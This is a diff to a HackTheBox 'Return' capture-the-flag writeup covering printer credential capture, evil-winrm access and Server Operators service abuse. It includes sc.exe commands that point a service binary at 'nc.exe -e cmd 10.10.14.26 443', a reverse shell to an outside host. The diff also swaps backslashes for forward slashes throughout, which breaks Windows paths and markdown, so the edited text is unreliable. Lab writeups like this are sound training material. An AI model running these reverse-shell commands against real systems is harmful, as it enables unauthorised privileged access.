@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Return HackTheBox Easy Windows machine writeup covering Network Printer Abuse,
   abusing Server Operators Group, and Service Configuration Manipulation, with
@@ -90,7 +90,7 @@ In port 80 settings, a server configuration pointing to `print.return.local` via
 
 <figure><img src="../../../.gitbook/assets/image (2446).png" alt=""><figcaption></figcaption></figure>
 
-**Listen to Port 389**\
+**Listen to Port 389**/
 By placing `netcat` on the 389 port
 
 ```bash
@@ -130,25 +130,25 @@ Using `evil-winrm` to get a shell session with `svc-printer`:
 
 {% embed url="https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/integrity-levels" %}
 
-**Audit of the Groups of Members**\
-The `whoami /groups` command indicates that the user belongs to the `Mandatory Label\High Mandatory Level` group, allowing him to manage the services.
+**Audit of the Groups of Members**/
+The `whoami /groups` command indicates that the user belongs to the `Mandatory Label/High Mandatory Level` group, allowing him to manage the services.
 
 <figure><img src="../../../.gitbook/assets/image (2451).png" alt=""><figcaption></figcaption></figure>
 
-**Service manipulation for privilege escalation**\
+**Service manipulation for privilege escalation**/
 The user can potentially modify a service and restart it to execute a command with higher privileges.
 
 <figure><img src="../../../.gitbook/assets/image (1102).png" alt=""><figcaption></figcaption></figure>
 
-**Creation of a Service**\
+**Creation of a Service**/
 An attempt to create a shell reverse service is made with `sc.exe`, but without the necessary rights:
 
-<pre class="language-powershell"><code class="lang-powershell"><strong>sc.exe create reverse binPath="C:\Users\svc-printer\Desktop\nc.exe -e cmd 10.10.14.26 443"
+<pre class="language-powershell"><code class="lang-powershell"><strong>sc.exe create reverse binPath="C:/Users/svc-printer/Desktop/nc.exe -e cmd 10.10.14.26 443"
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/image (1105).png" alt=""><figcaption></figcaption></figure>
 
-**VMTools service modification**\
+**VMTools service modification**/
 To operate an existing service, `nc.exe` is transferred to the target machine, then the `VMTools` service is modified to run a shell reverse:
 
 * **Transfert de Netcat**
@@ -166,12 +166,12 @@ upload /home/jordan/Desktop/htb/return/content/nc.exe
 The idea here is to redirect the executable of a service to execute a shell reverse command, giving you potentially a session with high privileges if the service runs with `SYSTEM` privileges.
 
 ```powershell
-sc.exe config VMTools binPath="C:\Users\svc-printer\Desktop\nc.exe -e cmd 10.10.14.26 443"
+sc.exe config VMTools binPath="C:/Users/svc-printer/Desktop/nc.exe -e cmd 10.10.14.26 443"
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1107).png" alt=""><figcaption></figcaption></figure>
 
-**Restart Service**\
+**Restart Service**/
 After configuration, the service is restarted to launch the shell:
 
 <pre class="language-powershell"><code class="lang-powershell">sc.exe stop VMTools
